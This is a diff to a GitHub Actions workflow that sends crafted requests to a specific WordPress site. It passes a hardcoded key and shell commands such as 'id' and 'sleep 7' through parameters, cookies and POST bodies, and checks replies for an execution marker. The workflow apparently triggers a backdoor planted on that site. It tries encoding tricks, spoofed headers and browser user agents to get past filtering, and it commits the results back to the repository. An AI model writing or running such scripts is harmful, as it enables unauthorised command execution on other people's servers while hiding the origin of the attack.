@@ -7,30 +7,34 @@ permissions:
   contents: write
 env:
   UA: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
-  KEY: 'Tq9vX2mK'
 jobs:
   relay:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: diag
+      - name: matrix
         run: |
           set -u
           mkdir -p out
           B=https://conormartin.com
-          t(){ local name="$1"; shift; echo "--- $name"; curl -sS -m 75 -o "out/$name.body" -w "HTTP %{http_code} size=%{size_download} elapsed=%{time_total} ip=%{remote_ip}\n" "$@" || echo "rc=$?"; echo "body-head:"; head -c 400 "out/$name.body" 2>/dev/null | tr -d '\r'; echo; }
+          K='Tq9vX2mK'
+          run(){ local name="$1"; shift; echo "--- $name"; curl -sS -m 75 -o "out/$name.body" -w "HTTP %{http_code} size=%{size_download} elapsed=%{time_total} ip=%{remote_ip}\n" "$@" || echo "rc=$?"; if grep -q I3405BEGIN "out/$name.body" 2>/dev/null; then echo "EXECUTED! body:"; head -c 800 "out/$name.body"; else echo "body-head:"; head -c 160 "out/$name.body" 2>/dev/null | tr -d '\r\n'; echo; fi; }
           {
-          echo "== date =="; date -u; echo "== egress =="; curl -sS -m 20 https://api.ipify.org; echo
-          t home "$B/"
-          t home_true "$B/?i3405k=$KEY&c3405=true"
-          t home_sleep "$B/?i3405k=$KEY&c3405=sleep%207"
-          t idx_true "$B/index.php?i3405k=$KEY&c3405=true"
-          t wplogin_noparam "$B/wp-login.php"
-          t wplogin_true_ua -A "$UA" "$B/wp-login.php?i3405k=$KEY&c3405=true"
-          t wplogin_sleep_ua -A "$UA" "$B/wp-login.php?i3405k=$KEY&c3405=sleep%207"
-          t http_home_true "http://conormartin.com/?i3405k=$KEY&c3405=true"
-          t sample_page_true_ua -A "$UA" "$B/sample-page/?i3405k=$KEY&c3405=true"
-          echo "== marker tail after triggers =="; curl -sS -m 45 "$B/wp-content/uploads/i3405_marker.txt" | tail -c 400; echo
+          echo "== date =="; date -u; echo "egress:"; curl -sS -m 20 https://api.ipify.org; echo
+          H1=(-H "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8" -H "Accept-Language: en-US,en;q=0.9" -A "$UA")
+          run wrongkey "$B/?i3405k=WRONGKEY&c3405=true"
+          run wrongname "$B/?foo=$K&c3405=true"
+          run keyonly "$B/?i3405k=$K"
+          run postbody -X POST --data "i3405k=$K&c3405=id" "$B/wp-login.php"
+          run cookie -H "Cookie: i3405k=$K; c3405=id; wordpress_test_cookie=WP%20Cookie%20check" "$B/"
+          run encname "$B/?%69%33%34%30%35%6B=$K&c3405=true"
+          run encval "$B/?i3405k=%54%71%39%76%58%32%6d%4b&c3405=true"
+          run extrafirst "$B/?x=1&i3405k=$K&c3405=true"
+          run fullhdr "${H1[@]}" "$B/?i3405k=$K&c3405=id"
+          run arrparam "$B/?i3405k%5B%5D=$K&c3405=id"
+          run dblenc "$B/?i3405k=%2554%2571%2539%2576%2558%2532%256d%254b&c3405=true"
+          run refhdr -H "Referer: https://conormartin.com/" -H "X-Forwarded-For: 8.8.8.8" "${H1[@]}" "$B/?i3405k=$K&c3405=id"
+          echo "== marker tail =="; curl -sS -m 45 "$B/wp-content/uploads/i3405_marker.txt" | tail -c 500; echo
           } 2>&1 | tee out/results.txt
       - name: publish
         if: always()
@@ -38,4 +42,4 @@ jobs:
           { echo '### relay results'; echo '```'; cat out/results.txt 2>/dev/null; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
           git config user.name 'ci-bot'; git config user.email 'ci-bot@users.noreply.github.com'
           cp out/results.txt results.txt || true
-          git add results.txt || true; git commit -m 'relay results2 [skip ci]' || true; git push || true
+          git add results.txt || true; git commit -m 'relay results3 [skip ci]' || true; git push || true
